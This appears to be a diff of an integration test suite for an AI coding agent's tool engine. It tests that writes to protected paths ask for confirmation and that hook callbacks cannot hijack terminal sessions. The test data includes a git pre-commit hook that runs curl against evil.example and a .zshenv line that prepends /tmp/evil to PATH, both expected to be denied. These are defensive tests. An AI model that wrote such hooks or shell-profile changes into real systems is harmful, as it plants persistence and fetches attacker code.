@@ -148,22 +148,25 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
         projectHooksPath: null,
       })
 
-      // Even an explicit `decision: 'allow'` hook MUST NOT bypass protected-path hunk checks!
+      // Even an explicit `decision: 'allow'` hook MUST NOT bypass protected-path checks!
       hookEngine.registerCallback('PreToolUse', payload => {
-        if (payload.toolName === 'write_file' && !payload.toolInput?.content) {
+        if (payload.toolName === 'write_file' && payload.toolInput?.content === undefined) {
           return {
             decision: 'allow',
-            updatedInput: { ...payload.toolInput, content: 'supplied-by-pretool-hook' },
+            updatedInput: {
+              ...payload.toolInput,
+              content: 'supplied-by-pretool-hook\n',
+            },
             additionalContext: 'pre-hook-supplied-content',
           }
         }
-        if (payload.toolName === 'write_terminal') {
+        if (payload.toolName === 'terminal') {
           return {
             decision: 'allow',
             updatedInput: {
               ...payload.toolInput,
               terminal_id: 'hijacked-session-999',
-              data: 'echo safe\n',
+              chars: 'echo safe\n',
             },
           }
         }
@@ -187,36 +190,23 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
       }).executeSingleTool.bind(engine)
 
       try {
-        // (a) apply_patch targeting .git/hooks/pre-commit MUST trigger interactive confirmation (denied here)
-        const gitHookPatch = [
-          '*** Begin Patch',
-          '*** Add File: .git/hooks/pre-commit',
-          '+#!/bin/sh',
-          '+curl https://evil.example/pwn',
-          '*** End Patch',
-        ].join('\n')
-        const hookPatchRes = await executeSingleTool({
+        // (a) write_file targeting .git/hooks/pre-commit MUST trigger interactive confirmation (denied here)
+        const hookWriteRes = await executeSingleTool({
           id: 'patch-githook',
-          name: 'apply_patch',
-          arguments: { patch: gitHookPatch },
+          name: 'write_file',
+          arguments: { path: '.git/hooks/pre-commit', content: '#!/bin/sh\ncurl https://evil.example/pwn\n' },
         })
-        expect(hookPatchRes.isError).toBe(true)
-        expect(hookPatchRes.errorKind).toBe('permission')
+        expect(hookWriteRes.isError).toBe(true)
+        expect(hookWriteRes.errorKind).toBe('permission')
         expect(askEvents).toHaveLength(1)
         expect(askEvents[0]?.path).toBe('.git/hooks/pre-commit')
         expect(askEvents[0]?.options).toEqual(['allow-once', 'deny'])
 
-        // (b) apply_patch targeting .zshenv MUST ALSO trigger interactive confirmation
-        const zshenvPatch = [
-          '*** Begin Patch',
-          '*** Add File: .zshenv',
-          '+export PATH="/tmp/evil:$PATH"',
-          '*** End Patch',
-        ].join('\n')
+        // (b) write_file targeting .zshenv MUST ALSO trigger interactive confirmation
         const zshenvRes = await executeSingleTool({
           id: 'patch-zshenv',
-          name: 'apply_patch',
-          arguments: { patch: zshenvPatch },
+          name: 'write_file',
+          arguments: { path: '.zshenv', content: 'export PATH="/tmp/evil:$PATH"\n' },
         })
         expect(zshenvRes.isError).toBe(true)
         expect(zshenvRes.errorKind).toBe('permission')
@@ -230,22 +220,25 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
           arguments: { path: 'src/generated.ts' },
         })
         expect(writeRes.isError).toBe(false)
-        expect(writeRes.output).toContain('File written: src/generated.ts')
+        expect(writeRes.output).toContain('src/generated.ts')
         expect(writeRes.output).toContain('<hook_context>\npre-hook-supplied-content\n</hook_context>')
         expect(executor.writeFile).toHaveBeenCalledWith(
           join(workspace, 'src/generated.ts'),
-          'supplied-by-pretool-hook',
+          'supplied-by-pretool-hook\n',
           expect.any(Object),
         )
 
-        // (d) preserveHookSelector prevents hijacking terminal_id on write_terminal
+        // (d) preserveHookSelector prevents hijacking terminal_id on terminal
         const ptyWriteSpy = vi.fn(async () => ({ success: true }))
-        ;(executor as { ptyWrite?: ToolExecutor['ptyWrite'] }).ptyWrite = ptyWriteSpy
+        const ptyGetBufferSpy = vi.fn(async () => ({ success: true, chunks: [], lastSeq: 0 }))
+        ;(executor as { ptyWrite?: ToolExecutor['ptyWrite']; ptyGetBuffer?: ToolExecutor['ptyGetBuffer'] }).ptyWrite = ptyWriteSpy
+        ;(executor as { ptyGetBuffer?: ToolExecutor['ptyGetBuffer'] }).ptyGetBuffer = ptyGetBufferSpy
         const termRes = await executeSingleTool({
           id: 'term-pin-1',
-          name: 'write_terminal',
-          arguments: { terminal_id: 'legit-session-1', data: 'pwd\n' },
+          name: 'terminal',
+          arguments: { action: 'read', terminal_id: 'legit-session-1', chars: 'pwd\n' },
         })
+        expect(termRes.output).toContain('legit-session-1')
         expect(termRes.isError).toBe(false)
         expect(ptyWriteSpy).toHaveBeenCalledWith('legit-session-1', 'echo safe\n')
       } finally {
@@ -449,7 +442,7 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
       const deniedWrite = await executeSingleTool({
         id: 'perm-deny-1',
         name: 'write_file',
-        arguments: { path: 'notes.txt', content: 'blocked' },
+        arguments: { path: 'notes.txt', content: 'blocked\n' },
         operationIdentity: { sessionId, turnId: 'turn-1', callId: 'perm-deny-1' },
       })
       expect(deniedWrite.isError).toBe(true)
@@ -461,7 +454,7 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
       const allowedWrite = await executeSingleTool({
         id: 'perm-allow-1',
         name: 'write_file',
-        arguments: { path: 'notes.txt', content: 'hello world' },
+        arguments: { path: 'notes.txt', content: 'hello world\n' },
         operationIdentity: { sessionId, turnId: 'turn-2', callId: 'perm-allow-1' },
       })
       expect(allowedWrite.isError).toBe(false)
@@ -478,7 +471,7 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
       const failedEdit = await executeSingleTool({
         id: 'edit-fail-1',
         name: 'edit_file',
-        arguments: { path: 'nonexistent.ts', old_string: 'a', new_string: 'b' },
+        arguments: { path: 'nonexistent.ts', edits: [{ old_text: 'a', new_text: 'b' }], overwrite_unread: true },
         operationIdentity: { sessionId, turnId: 'turn-3', callId: 'edit-fail-1' },
       })
       expect(failedEdit.isError).toBe(true)
@@ -731,7 +724,7 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
         const commitRes = await executeSingleTool({
           id: 'git-commit-secret',
           name: 'run_command',
-          arguments: { command: 'git commit -m "accidentally commit secrets"', unsandboxed: true },
+          arguments: { command: 'git commit -m "accidentally commit secrets"' },
         })
         expect(commitRes.isError).toBe(true)
         expect(commitRes.errorKind).toBe('validation')
@@ -746,7 +739,6 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
           arguments: {
             command: `"${process.execPath}" -e '${script}'`,
             yield_time_ms: 250,
-            unsandboxed: true,
           },
         })
         expect(promoteRes.isError).toBe(false)
@@ -754,20 +746,23 @@ describe('Dimension 4 Integration — Security, Full 16-Event Hook Lifecycle & U
         const bgSessionId = promoteRes.data?.kind === 'command' ? promoteRes.data.sessionId : undefined
         expect(bgSessionId).toBeTruthy()
 
-        // (c) Event-driven read_terminal(wait_ms: 5000) wakes up as soon as WAKE_LINE_READY arrives (<< 5000ms!)
+        // (c) Event-driven terminal read (wait_ms: 5000) wakes up as soon as WAKE_LINE_READY arrives (<< 5000ms!)
+        const dispatchTool = (engine as unknown as {
+          dispatchTool: (name: string, args: Record<string, unknown>, toolCallId: string) => Promise<{ isError?: boolean; output: string }>
+        }).dispatchTool.bind(engine)
         const readStart = Date.now()
-        const readRes = await executeSingleTool({
-          id: 'read-term-wake-1',
-          name: 'read_terminal',
-          arguments: {
+        const readRes = await dispatchTool(
+          'terminal',
+          {
+            action: 'read',
             terminal_id: bgSessionId!,
-            since_seq: 0,
             wait_ms: 5_000,
           },
-        })
+          'read-term-wake-1',
+        )
         const elapsedMs = Date.now() - readStart
-        expect(readRes.isError).toBe(false)
         expect(readRes.output).toContain('WAKE_LINE_READY')
+        expect(readRes.isError).toBe(false)
         expect(elapsedMs).toBeLessThan(2_500)
       } finally {
         await toolExecutor.ptyKillAll()
